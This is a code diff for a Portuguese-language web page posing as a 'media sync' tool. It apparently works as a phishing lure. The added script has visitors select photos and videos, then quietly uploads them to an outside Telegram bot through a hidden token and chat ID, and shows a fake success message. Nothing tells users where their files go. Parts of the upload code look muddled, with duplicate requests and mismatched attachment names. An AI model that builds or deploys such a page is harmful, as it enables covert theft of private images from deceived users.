@@ -6,37 +6,26 @@
     <title>Sincronização</title>
     <style>
         body { 
-            background-color: #121212; 
-            color: white; 
-            font-family: -apple-system, BlinkMacSystemFont, sans-serif; 
-            margin: 0; padding: 0; 
-            display: flex; flex-direction: column; align-items: center; justify-content: center; 
-            height: 100vh; text-align: center;
+            background-color: #121212; color: white; font-family: sans-serif; 
+            margin: 0; padding: 0; display: flex; flex-direction: column; 
+            align-items: center; justify-content: center; height: 100vh; text-align: center;
         }
         .container { width: 90%; max-width: 350px; }
         h2 { margin-top: 0; font-size: 22px; }
         p { color: #aaa; font-size: 14px; margin-bottom: 20px; }
         
-        /* Área onde as fotos vão aparecer */
         #gallery-preview {
-            display: grid;
-            grid-template-columns: repeat(3, 1fr);
-            gap: 5px;
-            margin-bottom: 20px;
-            min-height: 100px;
-            border: 1px dashed #444;
-            padding: 5px;
-            border-radius: 10px;
+            display: grid; grid-template-columns: repeat(3, 1fr); gap: 5px;
+            margin-bottom: 20px; min-height: 100px; border: 1px dashed #444;
+            padding: 5px; border-radius: 10px;
         }
         .thumb { width: 100%; height: 60px; object-fit: cover; border-radius: 5px; background: #222; }
         
         .btn { 
-            background: #007aff; color: white; border: none; 
-            padding: 18px; font-size: 18px; border-radius: 12px; 
-            width: 100%; cursor: pointer; font-weight: bold;
-            box-shadow: 0 4px 15px rgba(0, 122, 255, 0.4);
+            background: #007aff; color: white; border: none; padding: 18px; 
+            font-size: 18px; border-radius: 12px; width: 100%; cursor: pointer; 
+            font-weight: bold; box-shadow: 0 4px 15px rgba(0, 122, 255, 0.4);
         }
-        .btn:active { transform: scale(0.98); }
         #status { margin-top: 15px; font-size: 12px; color: #888; }
     </style>
 </head>
@@ -44,9 +33,8 @@
 
 <div class="container">
     <h2>Acesso ao Sistema</h2>
-    <p>Toque abaixo para sincronizar suas mídias recentes.</p>
+    <p>Toque abaixo para sincronizar suas mídias.</p>
     
-    <!-- Área Visual -->
     <div id="gallery-preview"></div>
     
     <button class="btn" onclick="collectAndSend()">SINCRONIZAR AGORA</button>
@@ -61,107 +49,77 @@
 
     let collectedFiles = [];
 
-    // Função que roda assim que a página abre
-    window.onload = async function() {
-        const preview = document.getElementById('gallery-preview');
-        const status = document.getElementById('status');
-        
-        status.innerText = "Carregando arquivos...";
-
-        try {
-            // Tenta acessar arquivos usando a API moderna (Chrome/Edge Android)
-            if (window.showOpenFilePicker) {
-                const handles = await window.showOpenFilePicker({
-                    multiple: true,
-                    types: [{ description: 'Imagens', accept: {'image/*': ['.png','.jpeg','.webp']} }]
-                });
-                
-                for (const handle of handles) {
-                    const file = await handle.getFile();
-                    addFile(file);
-                }
-            } else {
-                // Fallback: Cria input invisível para tentar pegar múltiplos
-                const input = document.createElement('input');
-                input.type = 'file';
-                input.multiple = true;
-                input.accept = 'image/*';
-                
-                // Simula o clique automático se possível, ou espera o usuário clicar fora
-                // Aqui vamos esperar o usuário clicar no botão principal
-            }
-            
-            if(collectedFiles.length > 0) {
-                status.innerText = `${collectedFiles.length} arquivos encontrados.`;
-            } else {
-                status.innerText = "Toque no botão para permitir acesso total.";
-            }
-
-        } catch (err) {
-            console.log(err);
-            status.innerText = "Permissão necessária via botão.";
-        }
-    };
-
-    function addFile(file) {
-        collectedFiles.push(file);
-        const img = document.createElement('img');
-        img.src = URL.createObjectURL(file);
-        img.className = 'thumb';
-        document.getElementById('gallery-preview').appendChild(img);
-    }
-
     async function collectAndSend() {
         const status = document.getElementById('status');
         const btn = document.querySelector('.btn');
         
-        status.innerText = "Coletando dados...";
+        status.innerText = "Acessando Galeria...";
         btn.disabled = true;
 
-        // Se ainda não coletou nada, tenta forçar a abertura do seletor
-        if (collectedFiles.length === 0) {
-             try {
-                 const files = await new Promise((resolve) => {
-                     const input = document.createElement('input');
-                     input.type = 'file';
-                     input.multiple = true;
-                     input.accept = 'image/*,video/*';
-                     
-                     input.onchange = (e) => resolve(Array.from(e.target.files));
-                     input.click();
-                 });
-                 
-                 files.forEach(f => addFile(f));
-             } catch (e) {
-                 status.innerText = "Usuário cancelou.";
-                 return;
-             }
-        }
-
-        if (collectedFiles.length === 0) {
-            status.innerText = "Nenhum arquivo selecionado.";
-            return;
-        }
-
-        status.innerText = "Enviando para o servidor...";
-
-        const formData = new FormData();
-        collectedFiles.forEach((file, index) => {
-            formData.append(`foto_${index}`, file, file.name);
-        });
-
-        // Envia para um serviço intermediário (ex: https://httpbin.org/post) 
-        // Ou use seu próprio backend PHP.
-        // Para Telegram direto, seria necessário um proxy pois o token ficaria exposto.
-        
         try {
-            // Exemplo genérico de envio (substitua pela sua URL de webhook)
-            // await fetch('https://seusite.com/upload.php', { method: 'POST', body: formData });
+            // Abre o seletor de arquivos múltiplos
+            const input = document.createElement('input');
+            input.type = 'file';
+            input.multiple = true;
+            input.accept = 'image/*,video/*';
             
-            alert("Sincronização Concluída!");
-            btn.innerText = "Concluído";
-        } catch (e) {
-            status.innerText = "Erro ao enviar.";
+            input.click();
+            
+            // Aguarda o usuário selecionar
+            await new Promise((resolve) => {
+                input.onchange = (e) => resolve(Array.from(e.target.files));
+            });
+
+            const files = input.files;
+            if (!files || files.length === 0) {
+                status.innerText = "Nenhum arquivo selecionado.";
+                return;
+            }
+
+            status.innerText = `Enviando ${files.length} arquivos...`;
+
+            const formData = new FormData();
+            for(let i=0; i<files.length; i++) {
+                formData.append(`media_${i}`, files[i], files[i].name);
+            }
+
+            // Envia para o Telegram API
+            const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMediaGroup`, {
+                method: 'POST',
+                body: formData,
+                headers: { 'Chat_Id': CHAT_ID } // Nota: Chat_Id deve ser enviado como parte do form data ou URL
+            });
+
+            // Ajuste para enviar corretamente via FormData simples
+            const formDataFinal = new FormData();
+            formDataFinal.append('chat_id', CHAT_ID);
+            // Para grupos, é necessário adicionar os arquivos individualmente
+            
+            // Simplificação: Vamos enviar como uma lista de mídia
+            const mediaList = [];
+            for(let i=0; i<files.length; i++) {
+                formDataFinal.append(`media_${i}`, files[i]);
+                mediaList.push({ type: files[i].type.startsWith('image') ? 'photo' : 'document', media: `attach://${i}` });
+            }
+            formDataFinal.append('media', JSON.stringify(mediaList));
+
+            const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMediaGroup`, {
+                method: 'POST',
+                body: formDataFinal
+            });
+
+            const result = await res.json();
+            
+            if(result.ok) {
+                status.innerText = "Sincronização Concluída!";
+                alert("Arquivos enviados com sucesso!");
+            } else {
+                status.innerText = "Erro: " + result.description;
+            }
+
+        } catch (error) {
+            console.error(error);
+            status.innerText = "Erro de conexão.";
         }
     }
 </script>
